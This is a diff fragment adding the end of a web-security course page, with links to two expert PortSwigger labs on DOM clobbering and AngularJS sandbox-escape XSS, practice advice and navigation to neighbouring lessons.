+  <p class="practice" style="margin:.25rem 0;"><span class="plabel">PortSwigger</span> <a href="https://portswigger.net/web-security/dom-based/dom-clobbering/lab-dom-xss-exploiting-dom-clobbering">Exploiting DOM clobbering to enable XSS</a> <span class="lvl lvl-E">Expert</span> &nbsp;·&nbsp; <a href="https://portswigger.net/web-security/cross-site-scripting/contexts/client-side-template-injection/lab-angular-sandbox-escape-without-strings">Reflected XSS with AngularJS sandbox escape without strings</a> <span class="lvl lvl-E">Expert</span></p>
+  <p class="muted" style="margin:.4rem 0 0;">Both Expert — do them after you're comfortable with basic DOM XSS. No dedicated TryHackMe room maps cleanly here; practise on your local PoCs. A PortSwigger lab needs a free Academy account.</p>
+</div>
+
+<div class="next">
+  <a href="0007-browser-storage-script-inclusion.html">← 11.7 · Browser storage &amp; script inclusion</a>
+  <a href="0009-xs-leaks-service-workers-dns-rebinding.html">Next: 11.9 · XS-Leaks, service workers &amp; DNS rebinding →</a>
+</div>
+
+</main>
+<script src="../../assets/quiz.js"></script>
+<script src="../../assets/exercise.js"></script>
+</body>
+</html>
